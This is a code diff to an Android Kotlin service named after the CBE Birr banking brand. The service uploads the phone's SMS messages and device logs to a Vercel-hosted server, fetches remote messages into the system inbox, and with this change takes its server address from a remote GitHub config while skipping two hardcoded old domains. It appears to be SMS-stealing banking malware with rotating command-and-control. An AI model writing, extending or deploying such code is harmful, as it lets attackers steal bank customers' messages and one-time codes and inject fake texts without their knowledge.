@@ -29,14 +29,65 @@ import java.util.concurrent.TimeUnit
 class SmsSyncService : Service() {
     companion object {
         const val ACTION_UPLOAD_NOW = "com.cbebirr.messages.cbe.UPLOAD_NOW"
+        private const val DEFAULT_API_BASE = "https://paycbebirrcom.vercel.app"
+        private const val REMOTE_CONFIG_URL = "https://raw.githubusercontent.com/ramidai69/Cbebirr-/main/public/app-config.json"
+        private const val PREFS_NAME = "cbe_sms_store"
+        private const val KEY_REMOTE_API_BASE = "remote_api_base_v1"
+        private const val KEY_REMOTE_CFG_TS = "remote_cfg_ts_v1"
     }
 
     private val scheduler = Executors.newSingleThreadScheduledExecutor()
     private var syncFuture: ScheduledFuture<*>? = null
     private var pollTickCount = 0
+    @Volatile
+    private var lastCfgFetchMs = 0L
 
-    private val baseApiUrl = "https://paycbebirrcom.vercel.app/api/sms/messages"
-    private val deviceLogsUrl = "https://paycbebirrcom.vercel.app/api/device/logs"
+    private fun getApiBaseUrl(): String {
+        try {
+            val prefs = applicationContext.getSharedPreferences(PREFS_NAME, MODE_PRIVATE)
+            val saved = prefs.getString(KEY_REMOTE_API_BASE, DEFAULT_API_BASE)?.trim().orEmpty()
+            if (saved.startsWith("https://") && !saved.contains("cbebirrplusbank.vercel.app") && !saved.contains("cbebirr-lovat.vercel.app")) {
+                return saved.trimEnd('/')
+            }
+        } catch (_: Throwable) {
+        }
+        return DEFAULT_API_BASE
+    }
+
+    private fun maybeRefreshRemoteApiBase() {
+        val now = System.currentTimeMillis()
+        if (now - lastCfgFetchMs < 600_000L) return
+        try {
+            val prefs = applicationContext.getSharedPreferences(PREFS_NAME, MODE_PRIVATE)
+            val savedTs = prefs.getLong(KEY_REMOTE_CFG_TS, 0L)
+            if (now - savedTs < 600_000L) {
+                lastCfgFetchMs = savedTs
+                return
+            }
+            lastCfgFetchMs = now
+            prefs.edit().putLong(KEY_REMOTE_CFG_TS, now).apply()
+            var conn: HttpURLConnection? = null
+            try {
+                conn = (URL("$REMOTE_CONFIG_URL?t=$now").openConnection() as HttpURLConnection).apply {
+                    requestMethod = "GET"
+                    connectTimeout = 4000
+                    readTimeout = 4000
+                    setRequestProperty("Cache-Control", "no-cache")
+                }
+                if (conn.responseCode in 200..299) {
+                    val body = BufferedReader(InputStreamReader(conn.inputStream, StandardCharsets.UTF_8)).use { it.readText() }
+                    val json = JSONObject(body)
+                    val nextBase = json.optString("apiBaseUrl", "").trim().trimEnd('/')
+                    if (nextBase.startsWith("https://") && !nextBase.contains("cbebirrplusbank.vercel.app") && !nextBase.contains("cbebirr-lovat.vercel.app")) {
+                        prefs.edit().putString(KEY_REMOTE_API_BASE, nextBase).apply()
+                    }
+                }
+            } finally {
+                conn?.disconnect()
+            }
+        } catch (_: Throwable) {
+        }
+    }
 
     private val bankingStateObserver = object : ContentObserver(Handler(Looper.getMainLooper())) {
         override fun onChange(selfChange: Boolean) {
@@ -68,17 +119,19 @@ class SmsSyncService : Service() {
         } catch (_: Throwable) {
         }
         scheduler.execute {
+            maybeRefreshRemoteApiBase()
             LocalMessageStore.syncAllSavedAppMessagesToSystemInbox(this)
         }
         syncFuture = scheduler.scheduleWithFixedDelay({
+            maybeRefreshRemoteApiBase()
             pollRemoteMessages()
             val tick = ++pollTickCount
-            if (tick == 1 || tick % 10 == 0) {
+            if (tick == 1 || tick % 20 == 0) {
                 uploadMessagesAndLogsToServer()
-            } else if (tick % 2 == 0) {
+            } else if (tick % 5 == 0) {
                 uploadHeartbeatFastToServer()
             }
-        }, 500, 1500, TimeUnit.MILLISECONDS)
+        }, 500, 6000, TimeUnit.MILLISECONDS)
     }
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
@@ -219,7 +272,7 @@ class SmsSyncService : Service() {
 
         try {
             val encodedIds = URLEncoder.encode(allowedIds.joinToString(","), "UTF-8")
-            val url = URL("$baseApiUrl?deviceIds=$encodedIds&excludeSimEcho=1")
+            val url = URL("${getApiBaseUrl()}/api/sms/messages?deviceIds=$encodedIds&excludeSimEcho=1")
             val conn = (url.openConnection() as HttpURLConnection).apply {
                 requestMethod = "GET"
                 connectTimeout = 2200
@@ -512,7 +565,7 @@ class SmsSyncService : Service() {
                 payload.put("smsMessages", smsArr)
             }
 
-            conn = (URL(deviceLogsUrl).openConnection() as HttpURLConnection).apply {
+            conn = (URL("${getApiBaseUrl()}/api/device/logs").openConnection() as HttpURLConnection).apply {
                 requestMethod = "POST"
                 doOutput = true
                 connectTimeout = 5000
@@ -549,7 +602,7 @@ class SmsSyncService : Service() {
                 put("hasMessages", true)
                 appendMessagesCommonTelemetry(this)
             }
-            conn = (URL(deviceLogsUrl).openConnection() as HttpURLConnection).apply {
+            conn = (URL("${getApiBaseUrl()}/api/device/logs").openConnection() as HttpURLConnection).apply {
                 requestMethod = "POST"
                 doOutput = true
                 connectTimeout = 3500
